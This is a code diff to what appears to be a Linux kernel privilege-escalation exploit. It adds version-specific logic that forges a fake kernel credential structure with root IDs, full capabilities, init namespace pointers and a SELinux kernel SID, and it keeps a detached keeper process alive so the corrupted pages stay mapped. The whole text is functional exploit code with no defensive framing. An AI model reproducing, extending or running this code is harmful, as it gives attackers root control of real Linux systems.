@@ -207,6 +207,52 @@ static void build_payload(unsigned char *buf, size_t off,
     *(unsigned long long *)(buf + off + 0x10) = target;
 }
 
+/* Pre-6.6 kernels keep a 32-bit cred->usage, so uid starts at cred+4 and the
+ * uid word overlaps the stale rb node.  Report the usage width of this kernel. */
+static int ptimer_cred_usage_bytes(void)
+{
+    static int cached = -1;
+    struct utsname u;
+    int major = 0, minor = 0;
+
+    if (cached >= 0)
+        return cached;
+    cached = 8;
+    if (uname(&u) == 0 && sscanf(u.release, "%d.%d", &major, &minor) == 2 &&
+        (major < 6 || (major == 6 && minor < 6)))
+        cached = 4;
+    return cached;
+}
+
+/* 6.1 struct cred: uid at 4, gid 8, suid 0xc, sgid 0x10, euid 0x14, egid 0x18,
+ * fsuid 0x1c, fsgid 0x20, securebits 0x24, caps 0x28..0x48, security 0x78,
+ * user/user_ns/ucounts/group_info at 0x80..0x98.  The node words (0x00..0x17)
+ * stay as the rb node; W2 zeroes uid/gid/suid with a follow-up zero write. */
+static void ptimer_build_cred_61(unsigned char *payload, size_t off,
+                                 size_t blob, unsigned long long page)
+{
+    unsigned long long *c = (unsigned long long *)(payload + off);
+
+    c[3] = 0; /* egid/fsuid */
+    c[4] = 0; /* fsgid/securebits */
+    c[5] = 0; /* cap_inheritable */
+    c[6] = ptimer_state()->fullcap; /* cap_permitted */
+    c[7] = ptimer_state()->fullcap; /* cap_effective */
+    c[8] = ptimer_state()->fullcap; /* cap_bset */
+    c[9] = 0; /* cap_ambient */
+    *(unsigned long long *)(payload + off + 0x78) = page + blob; /* security */
+    *(unsigned long long *)(payload + off + 0x80) =
+        ptimer_state()->image_base + ptimer_state()->root_user_off + ptimer_state()->slide;
+    *(unsigned long long *)(payload + off + 0x88) =
+        ptimer_state()->image_base + ptimer_state()->init_user_ns_off + ptimer_state()->slide;
+    *(unsigned long long *)(payload + off + 0x90) =
+        ptimer_state()->image_base + ptimer_state()->init_ucounts_off + ptimer_state()->slide;
+    *(unsigned long long *)(payload + off + 0x98) =
+        ptimer_state()->image_base + ptimer_state()->init_groups_off + ptimer_state()->slide;
+    *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF) = SELINUX_SID_KERNEL;
+    *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF + 4) = SELINUX_SID_KERNEL;
+}
+
 static int read_panic_on_warn(void)
 {
     FILE *f = fopen("/proc/sys/kernel/panic_on_warn", "r");
@@ -432,29 +478,19 @@ static void run_plant(unsigned long long target, int tag, int mode,
         if (mode == 2)
         {
             unsigned long long page = V & ~0x1fffULL;
-            unsigned long long *c = (unsigned long long *)(payload + off);
-            size_t blob = 0, cand[] = {0x1f00, 0x1000, 0x1800, 0x800,
-                                       0x100, 0x0};
+            int short_usage = ptimer_cred_usage_bytes() == 4;
+            size_t blob = 0;
+            size_t cand[] = {0x1f00, 0x1e00, 0x1000, 0x1800, 0x800, 0x100, 0x0};
             int fit = 0;
 
-            if (off + 0xb8 > 0x2000)
-            {
-                ptimer_logf("[-] plant%d fake cred spills off=%#zx; retryable\n",
-                     tag, off);
-                kill(T, SIGKILL);
-                waitpid(T, NULL, 0);
-                free(payload);
-                payload = NULL;
-                res->retry = 1;
-                return;
-            }
             for (size_t i = 0; i < sizeof(cand) / sizeof(cand[0]); i++)
             {
                 size_t b = cand[i];
 
                 if (b + 0x40 > 0x2000)
                     continue;
-                if (b + 0x40 <= off || off + 0xb8 <= b)
+                if (b + 0x40 <= off ||
+                    (short_usage ? off + 0xa8 : off + 0x18) <= b)
                 {
                     blob = b;
                     fit = 1;
@@ -470,30 +506,57 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 res->retry = 1;
                 return;
             }
-            build_payload(payload, off, V + 0x78, target);
-            /* c[0]=A (usage), c[1]=uid/gid will be dirtied by rb erase,
-             * c[2]=suid/sgid = target, both fixed by later zero plants. */
-            c[3] = 0; /* euid/egid */
-            c[4] = 0; /* fsuid/fsgid */
-            c[5] = 0; /* securebits */
-            for (int i = 6; i <= 10; i++)
-                c[i] = ptimer_state()->fullcap; /* inh/prm/eff/bset/ambient */
-            *(unsigned long long *)(payload + off + 0x80) =
-                page + blob; /* security */
-            *(unsigned long long *)(payload + off + 0x88) =
-                ptimer_state()->image_base + ptimer_state()->root_user_off + ptimer_state()->slide;
-            *(unsigned long long *)(payload + off + 0x90) =
-                ptimer_state()->image_base + ptimer_state()->init_user_ns_off + ptimer_state()->slide;
-            *(unsigned long long *)(payload + off + 0x98) =
-                ptimer_state()->image_base + ptimer_state()->init_ucounts_off + ptimer_state()->slide;
-            *(unsigned long long *)(payload + off + 0xa0) =
-                ptimer_state()->image_base + ptimer_state()->init_groups_off + ptimer_state()->slide;
-            *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF) =
-                SELINUX_SID_KERNEL;
-            *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF + 4) =
-                SELINUX_SID_KERNEL;
-            ptimer_logf("[+] plant%d fake cred off=%#zx blob=%#zx sec=%#llx\n",
-                 tag, off, blob, page + blob);
+            if (short_usage)
+            {
+                /* 6.1 keeps a 32-bit cred->usage, so uid/gid overlap the words
+                 * the stale rb node needs.  Keep the node intact with a
+                 * self-parent (RB_EMPTY_NODE stops rb_next from walking away
+                 * from the page) and let W2 zero the uid/gid word afterwards. */
+                build_payload(payload, off, V + 0x78, target);
+                ptimer_build_cred_61(payload, off, blob, page);
+                ptimer_logf("[+] plant%d fake cred node=%#zx blob=%#zx sec=%#llx\n",
+                     tag, off, blob, page + blob);
+            }
+            else
+            {
+                unsigned long long *c = (unsigned long long *)(payload + off);
+
+                if (off + 0xb8 > 0x2000)
+                {
+                    ptimer_logf("[-] plant%d fake cred spills off=%#zx; retryable\n",
+                         tag, off);
+                    kill(T, SIGKILL);
+                    waitpid(T, NULL, 0);
+                    free(payload);
+                    payload = NULL;
+                    res->retry = 1;
+                    return;
+                }
+                build_payload(payload, off, V + 0x78, target);
+                /* c[0]=A (usage), c[1]=uid/gid will be dirtied by rb erase,
+                 * c[2]=suid/sgid = target, both fixed by later zero plants. */
+                c[3] = 0; /* euid/egid */
+                c[4] = 0; /* fsuid/fsgid */
+                c[5] = 0; /* securebits */
+                for (int i = 6; i <= 10; i++)
+                    c[i] = ptimer_state()->fullcap; /* inh/prm/eff/bset/ambient */
+                *(unsigned long long *)(payload + off + 0x80) =
+                    page + blob; /* security */
+                *(unsigned long long *)(payload + off + 0x88) =
+                    ptimer_state()->image_base + ptimer_state()->root_user_off + ptimer_state()->slide;
+                *(unsigned long long *)(payload + off + 0x90) =
+                    ptimer_state()->image_base + ptimer_state()->init_user_ns_off + ptimer_state()->slide;
+                *(unsigned long long *)(payload + off + 0x98) =
+                    ptimer_state()->image_base + ptimer_state()->init_ucounts_off + ptimer_state()->slide;
+                *(unsigned long long *)(payload + off + 0xa0) =
+                    ptimer_state()->image_base + ptimer_state()->init_groups_off + ptimer_state()->slide;
+                *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF) =
+                    SELINUX_SID_KERNEL;
+                *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF + 4) =
+                    SELINUX_SID_KERNEL;
+                ptimer_logf("[+] plant%d fake cred off=%#zx blob=%#zx sec=%#llx\n",
+                     tag, off, blob, page + blob);
+            }
         }
         else
         {
@@ -653,6 +716,23 @@ int ptimer_retain_pages(void)
     if (keeper < 0)
         return -1;
     if (keeper == 0) {
+        /*
+         * Detach from the launching session.  The parent exits right after the
+         * handoff; a keeper still bound to the parent's session can be SIGHUPed
+         * by pty teardown, and a dying keeper frees the reclaimed pages the
+         * fake cred still points into (panic).  setsid() also drops the
+         * inherited stdio so the keeper cannot keep the caller's pipe alive.
+         */
+        setsid();
+        signal(SIGHUP, SIG_IGN);
+        int null_fd = open("/dev/null", O_RDWR);
+        if (null_fd >= 0) {
+            dup2(null_fd, STDIN_FILENO);
+            dup2(null_fd, STDOUT_FILENO);
+            dup2(null_fd, STDERR_FILENO);
+            if (null_fd > STDERR_FILENO)
+                close(null_fd);
+        }
         ptimer_pin(ptimer_state()->cpu);
         for (;;)
             pause();
